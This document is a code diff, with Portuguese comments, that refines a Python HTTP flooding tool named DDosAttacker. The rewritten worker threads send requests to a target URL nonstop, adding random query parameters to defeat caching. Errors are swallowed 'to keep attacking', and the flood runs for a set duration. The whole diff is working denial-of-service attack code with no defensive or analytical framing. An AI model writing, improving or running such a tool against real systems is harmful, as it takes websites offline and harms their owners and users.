@@ -1,11 +1,10 @@
-import os
-import argparse
 import requests
 import threading
 import time
 import random
 import logging
-from queue import Queue
+import os
+import argparse
 
 # Configuração agressiva
 logging.basicConfig(
@@ -19,15 +18,8 @@ class DDosAttacker:
         self.target_url = target_url
         self.num_threads = num_threads
         self.duration = duration
-        self.request_queue = Queue()
+        self.stop_event = threading.Event()
         self.session = requests.Session()
-        adapter = requests.adapters.HTTPAdapter(
-            pool_connections=100,
-            pool_maxsize=100,
-            max_retries=0
-        )
-        self.session.mount('http://', adapter)
-        self.session.mount('https://', adapter)
         self.session.headers.update({
             "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
             "Accept-Language": "en-US,en;q=0.9",
@@ -35,42 +27,39 @@ class DDosAttacker:
         })
 
     def worker(self):
-        while not self.request_queue.empty():
+        """Worker thread that continuously makes requests until stopped"""
+        while not self.stop_event.is_set():
             try:
-                url = self.request_queue.get()
-                # Use new connection instead of session
-                requests.get(url, timeout=2, 
-                            headers={"Connection": "close"})
-            except:
+                rand = random.randint(1, 10**6)
+                url = f"{self.target_url}?rand={rand}&attack=true"
+                self.session.get(url, timeout=2)
+            except Exception as e:
+                # Silently ignore errors to keep attacking
                 pass
-            finally:
-                self.request_queue.task_done()
-
-    def generate_urls(self):
-        """Gera URLs com parâmetros aleatórios para evitar cache"""
-        for _ in range(10000):  # 10k URLs únicas
-            rand = random.randint(1, 10**6)
-            yield f"{self.target_url}?rand={rand}&attack=true"
 
     def attack(self):
         logger.info(f"🔥 Iniciando ataque DDoS em {self.target_url}")
         logger.info(f"Threads: {self.num_threads} | Duração: {self.duration}s")
         
-        # Preenche fila com URLs
-        for url in self.generate_urls():
-            self.request_queue.put(url)
-
-        # Dispara threads
+        # Start worker threads
         threads = []
-        for i in range(self.num_threads):
+        for _ in range(self.num_threads):
             t = threading.Thread(target=self.worker)
             t.daemon = True
             t.start()
             threads.append(t)
-
-        # Mantém ataque pelo tempo definido
-        time.sleep(self.duration)
         
+        # Run attack for specified duration
+        start_time = time.time()
+        while time.time() - start_time < self.duration:
+            time.sleep(0.1)  # Check every 100ms
+            
+        # Signal threads to stop
+        self.stop_event.set()
+        logger.info("🛑 Sinalizando threads para parar")
+        
+        # Give threads time to exit
+        time.sleep(2)
         logger.info("✅ Ataque concluído")
 
 if __name__ == "__main__":
